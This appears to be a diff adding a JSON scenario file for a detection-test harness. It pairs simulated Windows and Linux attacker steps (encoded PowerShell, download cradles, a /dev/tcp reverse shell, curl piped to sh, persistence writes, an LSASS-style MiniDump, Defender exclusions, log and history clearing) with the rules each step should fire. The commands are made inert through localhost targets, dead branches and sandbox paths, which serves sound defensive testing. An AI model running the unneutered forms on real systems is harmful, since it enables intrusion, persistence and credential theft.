@@ -1,0 +1,601 @@
+{
+  "format": "securityiq.attack-sim/v1",
+  "windows": [
+    {
+      "id": "win-encoded-powershell",
+      "name": "Encoded Write-Output through PowerShell -EncodedCommand",
+      "technique": "T1059.001",
+      "step": "enc_powershell",
+      "expected_rules": [
+        "SIQ-WIN-EXEC-001"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "powershell.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "powershell.exe -NoProfile -EncodedCommand VwByAGkAdABlAC0ATwB1AHQAcAB1AHQAIAAnAHMAaQBxAC0AcwBpAG0AJwA="
+        }
+      ]
+    },
+    {
+      "id": "win-hidden-bypass",
+      "name": "Hidden PowerShell with execution policy bypass running Write-Output",
+      "technique": "T1059.001",
+      "step": "hidden_bypass",
+      "expected_rules": [
+        "SIQ-WIN-EXEC-004"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "powershell.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "powershell.exe -NoProfile -w hidden -ep bypass -Command Write-Output siq-sim"
+        }
+      ]
+    },
+    {
+      "id": "win-download-cradle-text",
+      "name": "Download-cradle text in a PowerShell command that never runs it",
+      "technique": "T1059.001",
+      "step": "cradle_string",
+      "expected_rules": [
+        "SIQ-WIN-EXEC-002"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "powershell.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "powershell.exe -NoProfile -Command if ($false) { IEX (New-Object Net.WebClient).DownloadString('http://127.0.0.1:9/x') }"
+        }
+      ]
+    },
+    {
+      "id": "win-amsi-string",
+      "name": "AMSI internals named in a PowerShell string",
+      "technique": "T1562.001",
+      "step": "amsi_string",
+      "expected_rules": [
+        "SIQ-WIN-EXEC-003"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "powershell.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "powershell.exe -NoProfile -Command $s='AmsiUtils'; Write-Output $s"
+        }
+      ]
+    },
+    {
+      "id": "win-office-spawns-shell",
+      "name": "A copy of PowerShell named WINWORD.EXE starts cmd /c exit",
+      "technique": "T1204.002",
+      "step": "office_chain",
+      "expected_rules": [
+        "SIQ-WIN-EXEC-005"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "cmd.exe",
+          "parent_name": "WINWORD.EXE",
+          "command_line": "\"C:\\Windows\\system32\\cmd.exe\" /c exit"
+        }
+      ]
+    },
+    {
+      "id": "win-web-server-spawns-shell",
+      "name": "A copy of PowerShell named w3wp.exe starts cmd /c whoami",
+      "technique": "T1505.003",
+      "step": "webshell_chain",
+      "expected_rules": [
+        "SIQ-WIN-EXEC-009"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "cmd.exe",
+          "parent_name": "w3wp.exe",
+          "command_line": "\"C:\\Windows\\system32\\cmd.exe\" /c whoami"
+        }
+      ]
+    },
+    {
+      "id": "win-mshta-inline",
+      "name": "mshta with an inline vbscript:close",
+      "technique": "T1218.005",
+      "step": "mshta_inline",
+      "expected_rules": [
+        "SIQ-WIN-EXEC-007"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "mshta.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "mshta.exe vbscript:close"
+        }
+      ]
+    },
+    {
+      "id": "win-certutil-local-url",
+      "name": "certutil -urlcache against a local file:// URL",
+      "technique": "T1105",
+      "step": "certutil_local",
+      "expected_rules": [
+        "SIQ-WIN-EXEC-015"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "certutil.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "certutil.exe -urlcache -f file:///C:/siq-sim/source.txt C:\\siq-sim\\copy.txt"
+        }
+      ]
+    },
+    {
+      "id": "win-certutil-decode",
+      "name": "certutil -encode then -decode of a text file",
+      "technique": "T1140",
+      "step": "certutil_decode",
+      "expected_rules": [
+        "SIQ-WIN-EXEC-016"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "certutil.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "certutil.exe -decode C:\\siq-sim\\source.b64 C:\\siq-sim\\decoded.txt"
+        }
+      ]
+    },
+    {
+      "id": "win-run-key",
+      "name": "Run key value pointing at notepad.exe, removed afterwards",
+      "technique": "T1547.001",
+      "step": "runkey",
+      "expected_rules": [
+        "SIQ-WIN-PERS-002"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "reg.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "reg.exe add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v SiqSim /t REG_SZ /d C:\\Windows\\System32\\notepad.exe /f"
+        }
+      ]
+    },
+    {
+      "id": "win-scheduled-task",
+      "name": "Scheduled task that runs cmd /c exit, deleted afterwards",
+      "technique": "T1053.005",
+      "step": "schtask",
+      "expected_rules": [
+        "SIQ-WIN-PERS-004",
+        "SIQ-WIN-PERS-003"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "schtasks.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "schtasks.exe /create /tn SiqSimTask /tr \"cmd.exe /c exit\" /sc once /st 23:59 /f"
+        }
+      ]
+    },
+    {
+      "id": "win-service-create",
+      "name": "Demand-start service for cmd /c exit, never started, deleted",
+      "technique": "T1543.003",
+      "step": "svc_create",
+      "expected_rules": [
+        "SIQ-WIN-PERS-005"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "sc.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "sc.exe create SiqSimSvc binPath= \"C:\\Windows\\System32\\cmd.exe /c exit\" start= demand"
+        }
+      ]
+    },
+    {
+      "id": "win-local-admin",
+      "name": "Throwaway local user added to Administrators, deleted afterwards",
+      "technique": "T1098",
+      "step": "local_admin",
+      "expected_rules": [
+        "SIQ-WIN-PERS-011",
+        "SIQ-WIN-PRIV-001"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "net.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "net.exe user siqsim Siq!0123456789abcdefaA1 /add"
+        },
+        {
+          "process_name": "net.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "net.exe localgroup Administrators siqsim /add"
+        }
+      ]
+    },
+    {
+      "id": "win-eventlog-clear",
+      "name": "A SecurityIQ test event log is created and cleared",
+      "technique": "T1070.001",
+      "step": "eventlog_clear",
+      "expected_rules": [
+        "SIQ-WIN-DEF-001"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "wevtutil.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "wevtutil.exe cl SiqSimLog"
+        }
+      ]
+    },
+    {
+      "id": "win-defender-exclusion",
+      "name": "Defender exclusion for a non-existent folder, removed at once",
+      "technique": "T1562.001",
+      "step": "defender_exclusion",
+      "expected_rules": [
+        "SIQ-WIN-DEF-002"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "powershell.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "powershell.exe -NoProfile -Command Add-MpPreference -ExclusionPath C:\\siq-sim\\nonexistent-siq; Remove-MpPreference -ExclusionPath C:\\siq-sim\\nonexistent-siq"
+        }
+      ]
+    },
+    {
+      "id": "win-shadow-delete-pattern",
+      "name": "vssadmin delete shadows for a drive letter that does not exist",
+      "technique": "T1490",
+      "step": "shadow_delete_pattern",
+      "expected_rules": [
+        "SIQ-WIN-DEF-005"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "vssadmin.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "vssadmin.exe delete shadows /for=Z: /quiet"
+        }
+      ]
+    },
+    {
+      "id": "win-masquerade",
+      "name": "A copy of cmd.exe named svchost.exe runs from a test folder",
+      "technique": "T1036.005",
+      "step": "masquerade",
+      "expected_rules": [
+        "SIQ-WIN-DEF-009",
+        "SIQ-WIN-EXEC-011"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "svchost.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "C:\\siq-sim\\svchost.exe /c exit",
+          "process_path": "C:\\siq-sim\\svchost.exe"
+        }
+      ]
+    },
+    {
+      "id": "win-comsvcs-minidump",
+      "name": "comsvcs.dll MiniDump of a ping.exe the harness started (not LSASS)",
+      "technique": "T1003.001",
+      "step": "comsvcs_pattern",
+      "expected_rules": [
+        "SIQ-WIN-CRED-001"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "rundll32.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 4242 C:\\siq-sim\\ping.dmp full"
+        }
+      ]
+    },
+    {
+      "id": "win-discovery-burst",
+      "name": "whoami, ipconfig, hostname, tasklist and systeminfo in a row",
+      "technique": "T1087",
+      "step": "discovery",
+      "expected_rules": [
+        "SIQ-WIN-DISC-001"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "whoami.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "whoami.exe /all"
+        },
+        {
+          "process_name": "ipconfig.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "ipconfig.exe /all"
+        },
+        {
+          "process_name": "hostname.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "hostname.exe"
+        },
+        {
+          "process_name": "tasklist.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "tasklist.exe"
+        },
+        {
+          "process_name": "systeminfo.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "systeminfo.exe"
+        }
+      ]
+    },
+    {
+      "id": "win-psexec-service-name",
+      "name": "A copy of cmd.exe named PSEXESVC.exe runs /c exit",
+      "technique": "T1021.002",
+      "step": "psexesvc_name",
+      "expected_rules": [
+        "SIQ-WIN-LAT-001"
+      ],
+      "required": true,
+      "emulates": [
+        {
+          "process_name": "PSEXESVC.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "C:\\siq-sim\\PSEXESVC.exe /c exit",
+          "process_path": "C:\\siq-sim\\PSEXESVC.exe"
+        }
+      ]
+    },
+    {
+      "id": "win-wmic-process-create",
+      "name": "wmic process call create cmd /c exit (skipped where wmic is not installed)",
+      "technique": "T1047",
+      "step": "wmic_create",
+      "expected_rules": [
+        "SIQ-WIN-EXEC-008"
+      ],
+      "required": false,
+      "emulates": [
+        {
+          "process_name": "wmic.exe",
+          "parent_name": "powershell.exe",
+          "command_line": "wmic.exe process call create \"cmd.exe /c exit\""
+        }
+      ]
+    },
+    {
+      "id": "win-startup-file",
+      "name": "Text file in the user's Startup folder, removed afterwards (needs file telemetry)",
+      "technique": "T1547.001",
+      "step": "startup_file",
+      "expected_rules": [
+        "SIQ-WIN-PERS-008"
+      ],
+      "required": false
+    },
+    {
+      "id": "win-ransom-notes",
+      "name": "HOW_TO_DECRYPT.txt in three test folders (needs file telemetry)",
+      "technique": "T1486",
+      "step": "ransom_note",
+      "expected_rules": [
+        "SIQ-WIN-IMP-001",
+        "SIQ-WIN-IMP-002"
+      ],
+      "required": false
+    },
+    {
+      "id": "win-long-dns",
+      "name": "DNS query for a 60-character label under .invalid (needs DNS telemetry)",
+      "technique": "T1071.004",
+      "step": "long_dns",
+      "expected_rules": [
+        "SIQ-WIN-C2-001"
+      ],
+      "required": false
+    }
+  ],
+  "linux": [
+    {
+      "id": "lnx-reverse-shell-text",
+      "name": "Reverse-shell text after 'true ||' so it never runs",
+      "technique": "T1059.004",
+      "expected_rules": [
+        "SIQ-LNX-EXEC-001"
+      ],
+      "required": true,
+      "step": "revshell_text",
+      "emulates": [
+        {
+          "process_name": "sh",
+          "parent_name": "bash",
+          "command_line": "sh -c true || bash -i >& /dev/tcp/127.0.0.1/9 0>&1; sleep 3; :",
+          "argv": [
+            "sh",
+            "-c",
+            "true || bash -i >& /dev/tcp/127.0.0.1/9 0>&1; sleep 3; :"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx-curl-pipe-sh-text",
+      "name": "curl | sh after 'false &&' so it never runs",
+      "technique": "T1059.004",
+      "expected_rules": [
+        "SIQ-LNX-EXEC-002"
+      ],
+      "required": true,
+      "step": "curl_pipe_text",
+      "emulates": [
+        {
+          "process_name": "sh",
+          "parent_name": "bash",
+          "command_line": "sh -c false && curl -s http://127.0.0.1:9/x | sh; sleep 3; :",
+          "argv": [
+            "sh",
+            "-c",
+            "false && curl -s http://127.0.0.1:9/x | sh; sleep 3; :"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx-base64-pipe-sh",
+      "name": "base64 -d of 'echo siq-sim' piped into sh",
+      "technique": "T1140",
+      "expected_rules": [
+        "SIQ-LNX-EXEC-003"
+      ],
+      "required": true,
+      "step": "base64_pipe",
+      "emulates": [
+        {
+          "process_name": "sh",
+          "parent_name": "bash",
+          "command_line": "sh -c echo ZWNobyBzaXEtc2ltCg== | base64 -d | sh; sleep 3; :",
+          "argv": [
+            "sh",
+            "-c",
+            "echo ZWNobyBzaXEtc2ltCg== | base64 -d | sh; sleep 3; :"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx-cron-write",
+      "name": "Comment line written to a cron.d path under /tmp/siq-sim",
+      "technique": "T1053.003",
+      "expected_rules": [
+        "SIQ-LNX-PERS-001"
+      ],
+      "required": true,
+      "step": "cron_write",
+      "emulates": [
+        {
+          "process_name": "sh",
+          "parent_name": "bash",
+          "command_line": "sh -c echo \"# siq-sim\" > /tmp/siq-sim/etc/cron.d/siq; sleep 3; :",
+          "argv": [
+            "sh",
+            "-c",
+            "echo \"# siq-sim\" > /tmp/siq-sim/etc/cron.d/siq; sleep 3; :"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx-authorized-keys-write",
+      "name": "Comment line appended to an authorized_keys under /tmp/siq-sim",
+      "technique": "T1098.004",
+      "expected_rules": [
+        "SIQ-LNX-PERS-003"
+      ],
+      "required": true,
+      "step": "authkeys_write",
+      "emulates": [
+        {
+          "process_name": "sh",
+          "parent_name": "bash",
+          "command_line": "sh -c echo \"# siq-sim\" >> /tmp/siq-sim/root/.ssh/authorized_keys; sleep 3; :",
+          "argv": [
+            "sh",
+            "-c",
+            "echo \"# siq-sim\" >> /tmp/siq-sim/root/.ssh/authorized_keys; sleep 3; :"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx-sudoers-write",
+      "name": "Comment line written to a sudoers.d path under /tmp/siq-sim",
+      "technique": "T1136.001",
+      "expected_rules": [
+        "SIQ-LNX-PRIV-001"
+      ],
+      "required": true,
+      "step": "sudoers_write",
+      "emulates": [
+        {
+          "process_name": "sh",
+          "parent_name": "bash",
+          "command_line": "sh -c echo \"# siq-sim\" > /tmp/siq-sim/etc/sudoers.d/siq; sleep 3; :",
+          "argv": [
+            "sh",
+            "-c",
+            "echo \"# siq-sim\" > /tmp/siq-sim/etc/sudoers.d/siq; sleep 3; :"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx-shadow-read",
+      "name": "Zero bytes read from /etc/shadow",
+      "technique": "T1003.008",
+      "expected_rules": [
+        "SIQ-LNX-CRED-001"
+      ],
+      "required": true,
+      "step": "shadow_read",
+      "emulates": [
+        {
+          "process_name": "sh",
+          "parent_name": "bash",
+          "command_line": "sh -c head -c 0 /etc/shadow; sleep 3; :",
+          "argv": [
+            "sh",
+            "-c",
+            "head -c 0 /etc/shadow; sleep 3; :"
+          ]
+        }
+      ]
+    },
+    {
+      "id": "lnx-history-clear",
+      "name": "history -c and unset HISTFILE in a throwaway bash",
+      "technique": "T1070.003",
+      "expected_rules": [
+        "SIQ-LNX-DEF-001"
+      ],
+      "required": true,
+      "step": "history_clear",
+      "emulates": [
+        {
+          "process_name": "bash",
+          "parent_name": "bash",
+          "command_line": "bash -c history -c; unset HISTFILE; sleep 3; :",
+          "argv": [
+            "bash",
+            "-c",
+            "history -c; unset HISTFILE; sleep 3; :"
+          ]
+        }
+      ]
+    }
+  ]
+}
